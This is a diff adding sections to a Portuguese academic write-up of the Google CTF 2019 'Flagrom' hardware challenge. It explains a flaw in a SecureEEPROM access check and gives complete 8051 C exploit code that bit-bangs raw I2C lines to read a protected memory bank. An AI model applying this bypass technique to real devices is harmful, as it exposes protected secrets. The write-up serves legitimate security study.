@@ -47,6 +47,7 @@ Identificar e explorar uma vulnerabilidade no mecanismo de proteção da memóri
 Para isso, o participante recebe arquivos que permitem analisar o funcionamento do sistema, incluindo o código-fonte do firmware, sua versão compilada, o código de descrição da memória em SystemVerilog e um executável responsável pela simulação do ambiente.
 
 O principal objetivo técnico é demonstrar que a implementação do mecanismo de controle de acesso apresenta uma falha lógica que pode ser explorada por meio da manipulação direta da comunicação I²C.
+
 ---
 
 ## 2. Conceitos Teóricos:
@@ -133,13 +134,170 @@ Isso demonstra que a existência de controles de segurança não garante, por si
 
 ## 3. Tema e justificativa acadêmica
 
-xxx
+O desafio Google CTF 2019 – Flagrom foi escolhido por abordar um problema relevante na área de segurança da informação: a possibilidade de comprometer a confidencialidade de dados armazenados em dispositivos de hardware devido a falhas na implementação de mecanismos de proteção.
+
+Sua relevância acadêmica está relacionada à integração de diferentes áreas da computação, especialmente arquitetura de computadores, sistemas embarcados, programação de baixo nível, protocolos de comunicação e segurança de hardware.
+
+O desafio demonstra que mecanismos de controle de acesso podem apresentar vulnerabilidades mesmo quando foram projetados para impedir operações não autorizadas. Nesse caso, a falha está associada à lógica de validação dos endereços da memória SecureEEPROM, permitindo que operações de leitura ultrapassem as restrições inicialmente estabelecidas.
+
+Além disso, a atividade proporciona uma aplicação prática de conceitos teóricos, pois exige que o participante compreenda o funcionamento do microcontrolador Intel 8051, analise o protocolo I²C e interprete uma implementação de hardware descrita em SystemVerilog.
+
+Do ponto de vista acadêmico, o estudo contribui para o desenvolvimento de habilidades de análise crítica, investigação técnica, engenharia reversa e identificação de vulnerabilidades. Também permite compreender a importância da validação adequada de operações e da implementação correta de mecanismos de segurança em sistemas computacionais.
+
+Portanto, o desafio é relevante para o estudo de segurança de hardware, pois evidencia como uma falha aparentemente específica na lógica de um dispositivo pode comprometer a proteção de informações confidenciais.
 
 ---
 
 ## 4. Ambiente de reprodução
 
-xxx
+Recebemos **firmware.c**, um programa executado em um emulador Intel 8051, e **seeprom.sv**, um código-fonte **SystemVerilog** responsável por gerenciar a chamada **SecureEEPROM**. Após a execução do firmware, o emulador passa a executar o código de usuário fornecido pelo atacante.
+
+Em condições normais, o firmware/código do usuário estabelecia comunicação com a **EEPROM** por meio do protocolo **I2C**. 
+
+Esse protocolo segue as etapas descritas abaixo (observe que os detalhes da implementação do emulador foram desconsiderados):
+1. O código do usuário configura os dados necessários na região **XDATA**, no endereço **0xfe00**, com tamanho de **0x10 bytes**.
+2. O código do usuário configura o sinalizador **I2C_STATE** como 1, localizado na região **SFR**, no endereço **0xfc**, com tamanho de 1 byte.
+3. O código do usuário aguarda até que o valor de **I2C_STATE** seja alterado para 0. Nesse instante, a EEPROM realiza a leitura/gravação dos dados conforme a solicitação do código do usuário.
+4. O código do usuário obtém os dados da mesma região **XDATA**.
+
+Entretanto, temos acesso direto às portas **GPIO RAW_I2C_SCL e RAW_I2C_SDA**, utilizadas internamente pelo protocolo **I2C** e localizadas na região **SFR**, nos endereços **0xfa e 0xfb**, respectivamente. Esse acesso possibilita estabelecer comunicação direta com a EEPROM.
+
+A **EEPROM** organiza seus 256 bytes de dados em 4 bancos, indexados de 0 a 3, cada um contendo 64 bytes de dados. 
+O banco 1 armazena os dados de sinalização e possui seu bit de segurança ativado. 
+O código SystemVerilog da EEPROM contém uma vulnerabilidade durante operações consecutivas de leitura/escrita, pois verifica somente se o estado de segurança do endereço atual é igual ao do endereço seguinte, sem verificar se o endereço é realmente seguro ou não. 
+Essa vulnerabilidade não representa um problema significativo quando utilizamos exclusivamente o protocolo I2C conforme especificado. 
+
+Entretanto, como temos acesso direto às portas GPIO, podemos explorar essa falha seguindo as etapas apresentadas a seguir (utilizando enum i2c_state, sem o ACK):
+
+1. I2C_START-> I2C_LOAD_CONTROL (SEEPROM_I2C_ADDR_MEMORY | 0)-> I2C_LOAD_ADDRESS (63)conjuntosi2c_address_valid <= 1
+2. I2C_START-> I2C_LOAD_CONTROL (SEEPROM_I2C_ADDR_SECURE | 0b0001)define o banco 0 como seguro
+3. I2C_START-> I2C_LOAD_CONTROL (SEEPROM_I2C_ADDR_MEMORY | 1)-> I2C_READonde a leitura é bem-sucedida desde i2c_address_valid == 1, e prossegue para leitura contínua desdei2c_address_secure == i2c_next_address_secure
+4. Sinalizador de recebimento e impressão, byte a byte
+
+Abaixo, apresentamos a análise de como o código do usuário pode interagir com a **EEPROM** usando as portas **SCL/SDA** brutas:
+
+send_start:
+    scl = 0
+    sda = 1
+    scl = 1
+    sda = 0
+
+recv_ack:
+    scl = 0
+    scl = 1
+    return sda (0 == ACK, 1 == NACK)
+
+send_byte:
+for i in [0, 7]:
+    scl = 0
+    sda = (i'th bit from MSB)
+    scl = 1
+
+recv_byte:
+for i in [0, 7]:
+    scl = 0
+    scl = 1
+    (i'th bit from MSB) = sda
+
+send_stop:
+    scl = 0
+    sda = 0
+    scl = 1
+    sda = 1
+
+**Para que o usuário consiga explorar ele executa o código:**
+
+__sfr __at(0xff) POWEROFF;
+__sfr __at(0xfd) CHAROUT;
+
+__sfr __at(0xfa) RAW_I2C_SCL;
+__sfr __at(0xfb) RAW_I2C_SDA;
+
+const SEEPROM_I2C_ADDR_MEMORY = 0b10100000;
+const SEEPROM_I2C_ADDR_SECURE = 0b01010000;
+
+void print(const char *str)
+{
+    while (*str)
+    {
+        CHAROUT = *str++;
+    }
+}
+
+void send_start()
+{
+    RAW_I2C_SCL = 0;
+    RAW_I2C_SDA = 1;
+    RAW_I2C_SCL = 1;
+    RAW_I2C_SDA = 0;
+}
+
+void send_stop()
+{
+    RAW_I2C_SCL = 0;
+    RAW_I2C_SDA = 0;
+    RAW_I2C_SCL = 1;
+    RAW_I2C_SDA = 1;
+}
+
+void recv_ack()
+{
+    RAW_I2C_SCL = 0;
+    RAW_I2C_SCL = 1;
+    if (RAW_I2C_SDA)
+        print("NACK!!\n");
+}
+
+void send_byte(unsigned char byte)
+{
+    unsigned char i;
+    for (i = 0; i <= 7; i++)
+    {
+        RAW_I2C_SCL = 0;
+        RAW_I2C_SDA = ((byte >> (7 - i)) & 1) != 0;
+        RAW_I2C_SCL = 1;
+    }
+}
+
+unsigned char recv_byte()
+{
+    unsigned char byte = 0, i;
+    for (i = 0; i <= 7; i++)
+    {
+        RAW_I2C_SCL = 0;
+        RAW_I2C_SCL = 1;
+        byte = (2 * byte) | RAW_I2C_SDA;
+    }
+    return byte;
+}
+
+void main(void)
+{
+    unsigned char i;
+
+    send_start();
+    send_byte(SEEPROM_I2C_ADDR_MEMORY | 0);
+    recv_ack();
+    send_byte(63);  // end of bank 0, just before bank 1 (flag)
+    recv_ack();  // i2c_address_valid <= 1
+
+    send_start();
+    send_byte(SEEPROM_I2C_ADDR_SECURE | 0b0001);  // secure bank 0
+    recv_ack();
+
+    send_start();
+    send_byte(SEEPROM_I2C_ADDR_MEMORY | 1);
+
+    for (i = 0; i <= 63; i++)
+    {
+        recv_ack();
+        CHAROUT = recv_byte();
+    }
+
+    send_stop();
+
+    POWEROFF = 1;
+}
 
 ---
 
